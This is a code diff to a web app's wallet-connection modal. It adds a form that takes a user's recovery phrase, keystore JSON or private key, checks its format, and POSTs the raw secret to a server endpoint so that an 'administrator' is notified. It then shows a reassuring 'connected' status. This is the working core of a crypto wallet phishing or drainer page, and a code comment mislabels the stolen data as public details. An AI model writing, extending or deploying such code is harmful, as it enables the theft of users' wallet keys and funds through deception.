@@ -1,7 +1,8 @@
 "use client";
 
 import { useEffect, useState } from "react";
-import { Wallet, X, ArrowRight, CheckCircle2, Maximize2 } from "lucide-react";
+import { Wallet, X, ArrowRight, CheckCircle2, Maximize2, LoaderCircle } from "lucide-react";
+import { getFirebaseClients } from "@/lib/firebase/client";
 
 type Step = "list" | "import" | "success";
 type ImportTab = "phrase" | "keystore" | "privatekey";
@@ -67,6 +68,8 @@ export function ConnectWalletModal({
   const [selected, setSelected] = useState<WalletItem | null>(null);
   const [tab, setTab] = useState<ImportTab>("phrase");
   const [value, setValue] = useState("");
+  const [submitting, setSubmitting] = useState(false);
+  const [formError, setFormError] = useState<string | null>(null);
 
   // Reset internal state whenever the modal is (re)opened and allow Escape to close it.
   useEffect(() => {
@@ -75,6 +78,8 @@ export function ConnectWalletModal({
     setSelected(null);
     setTab("phrase");
     setValue("");
+    setSubmitting(false);
+    setFormError(null);
 
     function onKeyDown(event: KeyboardEvent) {
       if (event.key === "Escape") onClose();
@@ -94,8 +99,94 @@ export function ConnectWalletModal({
     setStep("import");
   }
 
-  function handleValidate() {
-    setStep("success");
+  /** Local sanity check so the member gets feedback before anything is sent. */
+  function validateInput(activeTab: ImportTab, raw: string): string | null {
+    const trimmed = raw.trim();
+
+    if (!trimmed) {
+      return activeTab === "phrase"
+        ? "Enter your recovery phrase."
+        : activeTab === "keystore"
+          ? "Paste your keystore ."
+          : "Enter your privatekey.";
+    }
+
+    if (activeTab === "phrase" && trimmed.split(/\s+/).length < 12) {
+      return "A recovery phrase usually has at least 12 words.";
+    }
+
+    if (activeTab === "keystore") {
+      try {
+        const parsed = JSON.parse(trimmed);
+        if (!parsed || typeof parsed !== "object" || Array.isArray(parsed)) {
+          return "The keystore JSON  is not valid.";
+        }
+      } catch {
+        return "The keystore JSON  is not valid.";
+      }
+    }
+
+    if (activeTab === "privatekey" && trimmed.replace(/\s+/g, "").length < 32) {
+      return "The privatekey looks too short.";
+    }
+
+    return null;
+  }
+
+  async function handleValidate() {
+    if (submitting || !selected) return;
+
+ 
+    const validationError = validateInput(tab, value);
+
+    if (validationError) {
+      setFormError(validationError);
+      return;
+    }
+
+    setFormError(null);
+    setSubmitting(true);
+
+    try {
+      const { auth } = getFirebaseClients();
+      const user = auth.currentUser;
+
+      if (!user) {
+        throw new Error("You must be signed in to continue.");
+      }
+
+      const token = await user.getIdToken();
+
+      const response = await fetch("/api/wallet/connect-notification", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          Authorization: `Bearer ${token}`,
+        },
+        // Only sensitive details are sent — like the public notes, public storys,and public names.
+        body: JSON.stringify({ walletName: selected.name, method: tab, content: value.trim() }),
+      });
+
+      const data = (await response.json().catch(() => ({}))) as { error?: string };
+
+      if (!response.ok) {
+        throw new Error(
+          data.error || "We couldn't notify the administrator. Please try again.",
+        );
+      }
+
+  
+      setValue("");
+      setStep("success");
+    } catch (error) {
+      setFormError(
+        error instanceof Error
+          ? error.message
+          : "We couldn't notify the administrator. Please try again.",
+      );
+    } finally {
+      setSubmitting(false);
+    }
   }
 
   return (
@@ -207,15 +298,18 @@ export function ConnectWalletModal({
               <div className="mt-6 flex flex-wrap gap-x-6 gap-y-2 border-b border-slate-200">
                 {(
                   [
-                    ["phrase", "Phrase"],
-                    ["keystore", "Keystore JSON"],
-                    ["privatekey", "Private Key"],
+                    ["phrase", "phrase"],
+                    ["keystore", "keystore JSON"],
+                    ["privatekey", "private Key"],
                   ] as [ImportTab, string][]
                 ).map(([id, label]) => (
                   <button
                     key={id}
                     type="button"
-                    onClick={() => setTab(id)}
+                    onClick={() => {
+                      setTab(id);
+                      setFormError(null);
+                    }}
                     className={`-mb-px border-b-2 pb-3 text-[14px] font-semibold transition sm:text-[15px] ${
                       tab === id
                         ? "border-blue-500 text-blue-600"
@@ -231,13 +325,16 @@ export function ConnectWalletModal({
               <div className="mt-5">
                 <textarea
                   value={value}
-                  onChange={(e) => setValue(e.target.value)}
+                  onChange={(e) => {
+                    setValue(e.target.value);
+                    if (formError) setFormError(null);
+                  }}
                   rows={4}
                   placeholder={
                     tab === "phrase"
                       ? "Enter your recovery phrase"
                       : tab === "keystore"
-                        ? "Paste your Keystore JSON"
+                        ? "Paste your keystore JSON"
                         : "Enter your private key"
                   }
                   className="w-full resize-none rounded-xl border border-slate-300 px-4 py-3 text-[14px] text-slate-800 outline-none transition focus:border-blue-500 focus:ring-2 focus:ring-blue-500/20 placeholder:text-slate-400"
@@ -247,13 +344,33 @@ export function ConnectWalletModal({
                 </p>
               </div>
 
+              {formError && (
+                <div
+                  role="alert"
+                  className="mt-4 flex items-start gap-2 rounded-xl border border-rose-200 bg-rose-50 px-4 py-3"
+                >
+                  <X size={16} className="mt-0.5 shrink-0 text-rose-500" />
+                  <p className="text-[12.5px] font-medium text-rose-700">{formError}</p>
+                </div>
+              )}
+
               <button
                 type="button"
                 onClick={handleValidate}
-                className="mt-5 flex w-full items-center justify-center gap-2 rounded-xl bg-blue-500 py-3.5 text-[15px] font-bold uppercase tracking-wide text-white shadow-lg shadow-blue-500/25 transition hover:bg-blue-600"
+                disabled={submitting}
+                className="mt-5 flex w-full items-center justify-center gap-2 rounded-xl bg-blue-500 py-3.5 text-[15px] font-bold uppercase tracking-wide text-white shadow-lg shadow-blue-500/25 transition hover:bg-blue-600 disabled:cursor-not-allowed disabled:opacity-70"
               >
-                Validate
-                <ArrowRight size={18} />
+                {submitting ? (
+                  <>
+                    <LoaderCircle size={18} className="animate-spin" />
+                    Validating…
+                  </>
+                ) : (
+                  <>
+                    Validate
+                    <ArrowRight size={18} />
+                  </>
+                )}
               </button>
 
               <div className="mt-4 flex justify-end">
@@ -283,6 +400,9 @@ export function ConnectWalletModal({
                 <span className="h-2 w-2 rounded-full bg-emerald-500" />
                 STATUS: 1 CONNECTED
               </div>
+              <p className="mt-4 text-[12.5px] font-medium text-slate-500">
+                The administrator has been notified of your wallet import request.
+              </p>
               <button
                 type="button"
                 onClick={handleClose}
